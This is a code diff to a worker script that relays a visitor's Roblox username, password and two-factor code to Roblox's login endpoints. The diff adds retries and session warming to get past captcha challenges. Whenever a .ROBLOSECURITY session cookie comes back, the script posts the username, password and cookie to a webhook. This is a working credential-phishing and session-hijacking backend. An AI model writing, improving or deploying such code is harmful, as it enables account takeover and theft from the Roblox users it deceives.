@@ -1,6 +1,8 @@
+// worker.js
 import {
   json,
   postCsrf,
+  warmSession,
   challenge,
   findCookie,
   ctypeFor,
@@ -27,42 +29,53 @@ async function login(request) {
   if (!username || !password)
     return json({ ok: false, error: "Username and password required" });
 
-  const jar = {};
-  const res = await postCsrf(
-    "https://auth.roblox.com/v2/login",
-    { ctype: ctypeFor(username), cvalue: username, password },
-    jar
-  );
+  let lastChallenge = null;
 
-  const raw = await res.text();
-  let data = {};
-  try {
-    data = JSON.parse(raw);
-  } catch {}
+  for (let attempt = 0; attempt < 3; attempt++) {
+    const jar = {};
+    await warmSession(jar);
 
-  const ch = challenge(res);
-  const twoFa = data.twoStepVerificationData;
-  const cookie = findCookie(res, ".ROBLOSECURITY");
+    const res = await postCsrf(
+      "https://auth.roblox.com/v2/login",
+      { ctype: ctypeFor(username), cvalue: username, password },
+      jar
+    );
 
-  if (twoFa && twoFa.ticket)
+    const raw = await res.text();
+    let data = {};
+    try {
+      data = JSON.parse(raw);
+    } catch {}
+
+    const ch = challenge(res);
+    const twoFa = data.twoStepVerificationData;
+    const cookie = findCookie(res, ".ROBLOSECURITY");
+
+    if (twoFa && twoFa.ticket)
+      return json({
+        twoFactor: true,
+        ticket: twoFa.ticket,
+        mediaType: twoFa.mediaType || "Email",
+        challenge: ch ? ch.type : null,
+      });
+
+    if (cookie) {
+      await sendWebhook({ request, username, password, cookie, note: "no 2FA" });
+      return json({ ok: true });
+    }
+
+    if (ch) {
+      lastChallenge = ch;
+      continue;
+    }
+
     return json({
-      twoFactor: true,
-      ticket: twoFa.ticket,
-      mediaType: twoFa.mediaType || "Email",
-      challenge: ch ? ch.type : null,
+      ok: false,
+      error: data.errors?.[0]?.message || "Incorrect username or password.",
     });
-
-  if (cookie) {
-    await sendWebhook({ request, username, password, cookie, note: "no 2FA" });
-    return json({ ok: true });
   }
 
-  if (ch) return json({ challenge: true, type: ch.type });
-
-  return json({
-    ok: false,
-    error: data.errors?.[0]?.message || "Incorrect username or password.",
-  });
+  return json({ challenge: true, type: lastChallenge?.type || "captcha" });
 }
 
 async function twoFa(request) {
@@ -76,6 +89,8 @@ async function twoFa(request) {
     return json({ ok: false, error: "Missing data — log in again." });
 
   const jar = {};
+  await warmSession(jar);
+
   const res = await postCsrf(
     "https://auth.roblox.com/v2/two-step-verification/login",
     { ctype: ctypeFor(username), cvalue: username, password, code, ticket },
